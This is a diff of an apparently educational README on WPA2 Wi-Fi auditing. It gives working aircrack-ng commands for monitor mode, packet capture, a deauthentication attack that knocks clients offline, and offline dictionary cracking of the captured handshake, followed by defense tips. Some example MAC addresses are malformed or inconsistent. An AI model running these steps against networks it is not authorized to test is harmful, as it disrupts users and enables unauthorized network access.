@@ -12,6 +12,8 @@ Table of Contents
 5. Cryptographic Brute-Forcing (Offline Analysis)
 
 **Technical Reference Table**
+
+
 Best Practices for Defense
 Prerequisites
 Installation and Usage
@@ -29,13 +31,19 @@ The Solution: Shifting to Monitor Mode allows the radio tap header to capture al
 Terminate interfering daemons (wpa_supplicant, NetworkManager)
 to prevent automated channel switching.
 sudo airmon-ng check kill
+
+
 Transition wlan0 to a virtual monitoring interface (wlan0mon).
 sudo airmon-ng start wlan0
+
+
 **2. Spectral Analysis & Reconnaissance**
 Using airodump-ng, we perform a passive scan of the 2.4GHz or 5GHz spectrum.
 
 BSSID: The hardware MAC address of the Access Point (AP).
+
 Beacons: Periodic frames sent by the AP to announce its presence.
+
 Data/s: Indicates active traffic, essential for choosing a target with connected clients.
 
 **3. Targeted Frame Filtering**
@@ -43,9 +51,13 @@ Once a target is selected, we must lock the hardware's frequency (Channel) to av
 
 Capture specific traffic and write to disk (.cap format)
 -c: Sets the fixed frequency channel.
+
 --bssid: Filters frames based on the AP's MAC address.
+
 -w: Prefixes the capture file for post-processing.
+
 sudo airodump-ng -c 2 --bssid E4:FO:C4:6T:56:T6 -w handshake_log wlan0
+
 **4. The 4-Way Handshake Trigger (Deauthentication)**
 The WPA/WPA2 4-Way Handshake occurs only when a client (Station) authenticates with an AP. To capture this without waiting for a new user, we use a Deauthentication Attack.
 
@@ -55,9 +67,13 @@ The Prize: During the re-connection, the exchange of the MIC (Message Integrity 
 
 Execution of the Deauth frame injection
 -0: Specifies the deauthentication frame type.
+
 15: Number of deauth bursts sent.
+
 -a: The target Access Point BSSID.
+
 sudo aireplay-ng -0 15 -a E4:FA:C4:0D:56:F5 wlan0
+
 **5. Cryptographic Brute-Forcing (Offline Analysis)**
 Now that we have the handshake saved in handshake_log-01.cap, we perform an offline dictionary attack.
 
@@ -70,15 +86,23 @@ aircrack-ng -w /usr/share/wordlists/rockyou.txt handshake_log-01.cap
 Technical Reference Table
 Command Component: airmon-ng
 Logic: Driver Level
+
+
 Technical Purpose: Manages kernel-level drivers for monitor mode.
 Command Component: airodump-ng
 Logic: Packet Sniffer
+
+
 Technical Purpose: Captures raw 802.11 frames and extracts metadata.
 Command Component: aireplay-ng
 Logic: Packet Injector
+
+
 Technical Purpose: Generates and injects custom frames into the RF medium.
 Command Component: aircrack-ng
 Logic: Cryptanalysis
+
+
 Technical Purpose: Multi-threaded CPU/GPU cracker for WPA/WEP hashes.
 Best Practices for Defense
 To defend against the attacks demonstrated in this documentation:
@@ -89,6 +113,7 @@ Disable WPS: Wi-Fi Protected Setup is a common entry point for PIN-based brute-f
 
 **Prerequisites**
 
+
 Kali Linux or a compatible distribution.
 Monitor mode supported WiFi adapter (e.g., Atheros chipset).
 Aircrack-ng suite installed (sudo apt install aircrack-ng).
@@ -96,7 +121,7 @@ Legal Disclaimer: These tools should only be used on your own networks for educa
 
 **Installation and Usage**
 
-Clone the repo: git clone https://github.com/cinar-repo/wpa2-handshake-audit.git
+
 Follow the steps in the README.
 Run example scripts (if added).
 
